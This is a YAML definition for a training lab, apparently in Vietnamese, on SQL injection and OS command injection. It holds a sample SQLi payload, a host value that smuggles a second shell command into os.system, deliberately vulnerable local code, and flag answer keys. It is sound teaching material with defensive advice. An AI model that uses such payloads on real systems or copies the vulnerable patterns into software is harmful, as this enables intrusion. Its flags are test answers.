@@ -1,0 +1,59 @@
+title: "OWASP 2025 A05: Injection - SQLi va Command Injection"
+description: >
+  Khai thac hai dang injection pho bien: SQL Injection va OS Command Injection.
+difficulty: medium
+category: Web Security
+max_score: 100
+time_limit_minutes: 70
+order_index: 105
+is_active: true
+objectives:
+  - "Bypass truy van SQL noi chuoi"
+  - "Khai thac command injection qua tham so host"
+  - "Viet cach fix bang parameterized query va allowlist"
+hints:
+  - "Payload SQLi thuong dung: ' OR '1'='1"
+  - "Voi command injection, thu chen dau ;"
+  - "Flag duoc in khi payload thanh cong"
+instructions: |
+  ## Buoc 1: SQL Injection
+
+  ```bash
+  python3 - <<'PY'
+  import sqlite3
+  db = sqlite3.connect("/tmp/injection.db")
+  db.execute("CREATE TABLE IF NOT EXISTS users(username TEXT, password TEXT, flag TEXT)")
+  db.execute("DELETE FROM users")
+  db.execute("INSERT INTO users VALUES ('admin','secret','FLAG{a05_sqli_bypass_success}')")
+  db.commit()
+  user = "' OR '1'='1"
+  q = "SELECT flag FROM users WHERE username='%s' AND password='x'" % user
+  print(q)
+  print(db.execute(q).fetchall())
+  PY
+  ```
+
+  ## Buoc 2: Command Injection
+
+  ```bash
+  python3 - <<'PY'
+  import os
+  host = "127.0.0.1; echo FLAG{a05_command_injection_success}"
+  cmd = "ping -c 1 " + host
+  print("Running:", cmd)
+  os.system(cmd)
+  PY
+  ```
+
+  ## Phong thu
+
+  - SQL: dung prepared statements/parameterized query.
+  - Command: tranh shell=True/os.system voi input nguoi dung; dung allowlist va argv list.
+  - Validate input theo schema, encode output theo context.
+flags:
+  - description: "Bypass SQL query noi chuoi"
+    value: "FLAG{a05_sqli_bypass_success}"
+    points: 50
+  - description: "Khai thac OS command injection"
+    value: "FLAG{a05_command_injection_success}"
+    points: 50
